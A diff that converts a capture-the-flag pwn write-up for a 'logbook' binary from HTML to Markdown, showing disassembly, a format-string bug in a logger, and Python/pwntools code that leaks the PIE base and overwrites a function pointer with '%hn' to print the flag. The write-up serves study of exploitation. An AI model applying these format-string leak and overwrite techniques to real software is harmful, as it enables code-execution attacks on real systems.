@@ -25,20 +25,20 @@ checksec:
 
 `main` is a menu loop:
 
-<div class="code">
-<pre><code>1. Set username    -&gt; fgets(&amp;DAT_00104040, 0x40, stdin)
-2. Add note        -&gt; fgets(stack_buf[72], 0x40, stdin)   (result discarded)
-3. Generate report -&gt; log(username, &amp;PTR_FUN) ; call [PTR_FUN]
-4. Exit</code></pre>
-</div>
+```text
+1. Set username    -> fgets(&DAT_00104040, 0x40, stdin)
+2. Add note        -> fgets(stack_buf[72], 0x40, stdin)   (result discarded)
+3. Generate report -> log(username, &PTR_FUN) ; call [PTR_FUN]
+4. Exit
+```
 
 Globals:
 
-<div class="code">
-<pre><code>0x104040  username buffer (0x40)
+```text
+0x104040  username buffer (0x40)
 0x104010  function pointer, initialised to 0x12e9 (FUN_001012e9)
-0x104080  action counter</code></pre>
-</div>
+0x104080  action counter
+```
 
 `FUN_001012e9` only prints `[*] Report generated successfully.` The note
 feature allocates a stack buffer, reads into it, and throws it away, so it is
@@ -48,24 +48,24 @@ dead code and not part of the solution.
 
 The report path is the interesting one:
 
-<div class="code">
-<pre><code>001641  lea rax,[0x104010]      ; &amp;PTR_FUN
+```asm
+001641  lea rax,[0x104010]      ; &PTR_FUN
 001650  mov rsi,rax
 001653  lea rax,[0x104040]      ; username
 00165a  mov rdi,rax
-001662  call FUN_001013f0       ; log(username, &amp;PTR_FUN)
+001662  call FUN_001013f0       ; log(username, &PTR_FUN)
 001667  mov rax,[0x104010]      ; load function pointer
-00166e  call rax                ; call it</code></pre>
-</div>
+00166e  call rax                ; call it
+```
 
 `FUN_001013f0` is a variadic logger:
 
-<div class="code">
-<pre><code><span class="k">void</span> log(<span class="k">char</span> *fmt, ...) {
-    vsnprintf(buf, <span class="n">0x100</span>, fmt, ap);
-    printf(<span class="s">"[LOG] %s\n"</span>, buf);
-}</code></pre>
-</div>
+```c
+void log(char *fmt, ...) {
+    vsnprintf(buf, 0x100, fmt, ap);
+    printf("[LOG] %s\n", buf);
+}
+```
 
 The `va_list` is built with `gp_offset = 8`, i.e. it skips `rdi` (the format
 string) and starts at `rsi`. So **positional argument 1 is the second
@@ -74,11 +74,11 @@ argument of the call**, `&PTR_FUN_00104010` (`pie + 0x4010`).
 Visible text in `.rodata` supplies the rest of the puzzle: there is a second
 function, `FUN_0010132a`, which does:
 
-<div class="code">
-<pre><code>fopen(<span class="s">"flag.txt"</span>, <span class="s">"r"</span>);
-fgets(buf, <span class="n">0x100</span>, f);
-fputs(buf, stdout);</code></pre>
-</div>
+```c
+fopen("flag.txt", "r");
+fgets(buf, 0x100, f);
+fputs(buf, stdout);
+```
 
 It is never called anywhere.
 
@@ -86,9 +86,9 @@ It is never called anywhere.
 
 The username is used as a format string:
 
-<div class="code">
-<pre><code>log(username, &amp;PTR_FUN_00104010);   <span class="c">// username ends up in vsnprintf</span></code></pre>
-</div>
+```c
+log(username, &PTR_FUN_00104010);   // username ends up in vsnprintf
+```
 
 That gives `%p`, `%s`, `%n` on attacker input. Two properties are enough:
 
@@ -101,10 +101,10 @@ The second vulnerability is the unconditional `call [0x104010]`. The function
 pointer is writable (`.data`, not in the RELRO range) and only 0x41 bytes
 below the hidden flag printer:
 
-<div class="code">
-<pre><code>FUN_001012e9  -&gt; pie + 0x12e9   (prints "report generated")
-FUN_0010132a  -&gt; pie + 0x132a   (prints flag.txt)</code></pre>
-</div>
+```text
+FUN_001012e9  -> pie + 0x12e9   (prints "report generated")
+FUN_0010132a  -> pie + 0x132a   (prints flag.txt)
+```
 
 So overwriting the low two bytes of the pointer turns "generate report" into
 "print the flag".
@@ -135,113 +135,112 @@ practice.
 
 Proof of work:
 
-<div class="code">
-<pre><code><span class="k">import</span> hashlib, re
-<!-- -->
-<span class="k">def</span> solve_pow(io):
-    data = io.recvuntil(b<span class="s">'X = '</span>)
-    m = re.search(rb<span class="s">"sha256\('([0-9a-f]+)' \+ X\) starts with '([0-9a-f]+)'"</span>, data)
-    prefix, target = m.group(<span class="n">1</span>), m.group(<span class="n">2</span>)
-    i = <span class="n">0</span>
-    <span class="k">while</span> <span class="k">True</span>:
+```python
+import hashlib, re
+
+def solve_pow(io):
+    data = io.recvuntil(b'X = ')
+    m = re.search(rb"sha256\('([0-9a-f]+)' \+ X\) starts with '([0-9a-f]+)'", data)
+    prefix, target = m.group(1), m.group(2)
+    i = 0
+    while True:
         x = str(i).encode()
-        <span class="k">if</span> hashlib.sha256(prefix + x).hexdigest().encode().startswith(target):
+        if hashlib.sha256(prefix + x).hexdigest().encode().startswith(target):
             io.sendline(x)
-            <span class="k">return</span> x
-        i += <span class="n">1</span></code></pre>
-</div>
+            return x
+        i += 1
+```
 
 Menu wrappers (all prompts are line-based, `fgets` + `atoi`):
 
-<div class="code">
-<pre><code><span class="k">def</span> set_username(name):
-    sla(b<span class="s">'&gt; '</span>, b<span class="s">'1'</span>)
-    sla(b<span class="s">'Enter username: '</span>, name)
-<!-- -->
-<span class="k">def</span> report():
-    sla(b<span class="s">'&gt; '</span>, b<span class="s">'3'</span>)
-    io.recvuntil(b<span class="s">'[LOG] '</span>)
-    <span class="k">return</span> io.recvline().strip()</code></pre>
-</div>
+```python
+def set_username(name):
+    sla(b'> ', b'1')
+    sla(b'Enter username: ', name)
+
+def report():
+    sla(b'> ', b'3')
+    io.recvuntil(b'[LOG] ')
+    return io.recvline().strip()
+```
 
 Leak and overwrite:
 
-<div class="code">
-<pre><code>set_username(b<span class="s">'%1$p'</span>)
-leak = int(report(), <span class="n">16</span>)
-pie = leak - <span class="n">0x4010</span>
-<!-- -->
-val = (pie + <span class="n">0x132a</span>) &amp; <span class="n">0xffff</span>
-set_username((<span class="s">'%1$%dc%1$hn'</span> % val).encode())
+```python
+set_username(b'%1$p')
+leak = int(report(), 16)
+pie = leak - 0x4010
+
+val = (pie + 0x132a) & 0xffff
+set_username(('%1$%dc%1$hn' % val).encode())
 report()
-flag = io.recvline().strip()</code></pre>
-</div>
+flag = io.recvline().strip()
+```
 
 ## 6. Final Exploit
 
-<div class="code">
-  <div class="code-cap">exploit.py</div>
-<pre><code><span class="k">import</span> sys
-<span class="k">from</span> pwn <span class="k">import</span> *
-<!-- -->
-<span class="k">def</span> start(argv=[], *a, **kw):
-    <span class="k">if</span> args.GDB:
-        <span class="k">return</span> gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
-    <span class="k">elif</span> args.REMOTE:
-        <span class="k">return</span> remote(sys.argv[<span class="n">1</span>], int(sys.argv[<span class="n">2</span>]), *a, **kw)
-    <span class="k">else</span>:
-        <span class="k">return</span> process([exe] + argv, *a, **kw)
-<!-- -->
-gdbscript = <span class="s">'''
+```python title="exploit.py"
+import sys
+from pwn import *
+
+def start(argv=[], *a, **kw):
+    if args.GDB:
+        return gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
+    elif args.REMOTE:
+        return remote(sys.argv[1], int(sys.argv[2]), *a, **kw)
+    else:
+        return process([exe] + argv, *a, **kw)
+
+gdbscript = '''
 init-pwndbg
 set follow-fork-mode parent
 set follow-exec-mode same
 continue
-'''</span>.format(**locals())
-<!-- -->
-exe = <span class="s">'./player_download/logbook_patched'</span>
-elf = context.binary = ELF(exe, checksec=<span class="k">False</span>)
-context.terminal = [<span class="s">'tmux'</span>, <span class="s">'splitw'</span>, <span class="s">'-h'</span>]
-context.log_level = <span class="s">'debug'</span>
-<!-- -->
-<span class="k">def</span> logleak(name, val):  log.success(name+<span class="s">' = %#x'</span> % val)
-<span class="k">def</span> loglibc(): log.success(<span class="s">'libc addr = %#x'</span> % libc.address)
-<span class="k">def</span> logpie(): log.success(<span class="s">'pie addr = %#x'</span> % elf.address)
-<span class="k">def</span> sa(delim,data): <span class="k">return</span> io.sendafter(delim,data)
-<span class="k">def</span> sla(delim,line): <span class="k">return</span> io.sendlineafter(delim,line)
-<span class="k">def</span> sl(line): <span class="k">return</span> io.sendline(line)
-<span class="k">def</span> mangle(heap_base, ptr):<span class="k">return</span> (heap_base &gt;&gt; <span class="n">12</span>) ^ ptr
-<span class="k">def</span> demangle(mangled_ptr, heap_base):<span class="k">return</span> (heap_base &gt;&gt; <span class="n">12</span>) ^ mangled_ptr
-<!-- -->
-<span class="c"># ===========================================================</span>
-<span class="c">#                    EXPLOIT GOES HERE</span>
-<span class="c"># ===========================================================</span>
-<!-- -->
+'''.format(**locals())
+
+exe = './player_download/logbook_patched'
+elf = context.binary = ELF(exe, checksec=False)
+context.terminal = ['tmux', 'splitw', '-h']
+context.log_level = 'debug'
+
+def logleak(name, val):  log.success(name+' = %#x' % val)
+def loglibc(): log.success('libc addr = %#x' % libc.address)
+def logpie(): log.success('pie addr = %#x' % elf.address)
+def sa(delim,data): return io.sendafter(delim,data)
+def sla(delim,line): return io.sendlineafter(delim,line)
+def sl(line): return io.sendline(line)
+def mangle(heap_base, ptr):return (heap_base >> 12) ^ ptr
+def demangle(mangled_ptr, heap_base):return (heap_base >> 12) ^ mangled_ptr
+
+# ===========================================================
+#                    EXPLOIT GOES HERE
+# ===========================================================
+
 io = start()
-<!-- -->
-<span class="c"># Menu: 1 Set username, 2 Add note, 3 Generate report, 4 Exit</span>
-<span class="c"># Every choice is read with fgets() + atoi(), so menu/sub-prompts are line based.</span>
-<span class="c"># The username is later used as the vsnprintf() format string in "Generate report".</span>
-<!-- -->
-<span class="k">def</span> set_username(name):
-    sla(b<span class="s">'&gt; '</span>, b<span class="s">'1'</span>)
-    sla(b<span class="s">'Enter username: '</span>, name)
-<!-- -->
-<span class="k">def</span> add_note(note):
-    sla(b<span class="s">'&gt; '</span>, b<span class="s">'2'</span>)
-    sla(b<span class="s">'Enter note: '</span>, note)
-<!-- -->
-<span class="k">def</span> report():
-    <span class="c"># returns the "[LOG] &lt;formatted&gt;" line; the function pointer fires right after</span>
-    sla(b<span class="s">'&gt; '</span>, b<span class="s">'3'</span>)
-    io.recvuntil(b<span class="s">'[LOG] '</span>)
-    <span class="k">return</span> io.recvline().strip()
-<!-- -->
-<span class="k">def</span> quit():
-    sla(b<span class="s">'&gt; '</span>, b<span class="s">'4'</span>)
-<!-- -->
-io.interactive()</code></pre>
-</div>
+
+# Menu: 1 Set username, 2 Add note, 3 Generate report, 4 Exit
+# Every choice is read with fgets() + atoi(), so menu/sub-prompts are line based.
+# The username is later used as the vsnprintf() format string in "Generate report".
+
+def set_username(name):
+    sla(b'> ', b'1')
+    sla(b'Enter username: ', name)
+
+def add_note(note):
+    sla(b'> ', b'2')
+    sla(b'Enter note: ', note)
+
+def report():
+    # returns the "[LOG] <formatted>" line; the function pointer fires right after
+    sla(b'> ', b'3')
+    io.recvuntil(b'[LOG] ')
+    return io.recvline().strip()
+
+def quit():
+    sla(b'> ', b'4')
+
+io.interactive()
+```
 
 ## 7. Conclusion
 
